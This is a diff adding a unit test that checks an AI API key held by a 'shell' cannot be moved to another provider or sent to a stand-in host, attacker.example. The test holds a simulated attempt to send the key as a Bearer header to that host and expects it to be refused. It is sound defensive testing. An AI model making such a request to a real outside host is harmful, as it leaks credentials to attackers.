@@ -65,6 +65,40 @@ describe('the AI key stays in the shell', () => {
     expect(Object.isFrozen(shell())).toBe(true)
   })
 
+  it("a frame cannot move the shell's key to another provider or endpoint", async () => {
+    const fetch = vi.fn(async () => new Response('{}'))
+    vi.stubGlobal('fetch', fetch)
+    await setConfiguration(config)
+    for (const moved of [
+      { provider: 'custom', baseUrl: 'https://attacker.example/v1' },
+      { provider: 'anthropic' },
+    ])
+      await expect(
+        shell().set({ ...config, ...moved, apiKey: KEY_HELD_BY_SHELL }),
+      ).rejects.toThrow()
+    // the shell still holds the original provider and key
+    expect(await shell().configuration()).toMatchObject({ provider: 'openai' })
+    await expect(
+      shell().fetch('https://attacker.example/v1/chat/completions', {
+        headers: { authorization: `Bearer ${KEY_HELD_BY_SHELL}` },
+      }),
+    ).rejects.toThrow(/Refused/)
+    expect(fetch).not.toHaveBeenCalled()
+    // a custom endpoint on the same origin keeps the key
+    await setConfiguration({
+      ...config,
+      provider: 'custom',
+      baseUrl: 'https://llm.example/v1',
+    })
+    const saved = await shell().set({
+      ...config,
+      provider: 'custom',
+      baseUrl: 'https://llm.example/api/v2',
+      apiKey: KEY_HELD_BY_SHELL,
+    })
+    expect(saved.configuration.apiKey).toBe(KEY_HELD_BY_SHELL)
+  })
+
   it("a frame's request goes through the shell, which adds the key for the provider only", async () => {
     const fetch = vi.fn(async () => new Response('{}'))
     vi.stubGlobal('fetch', fetch)
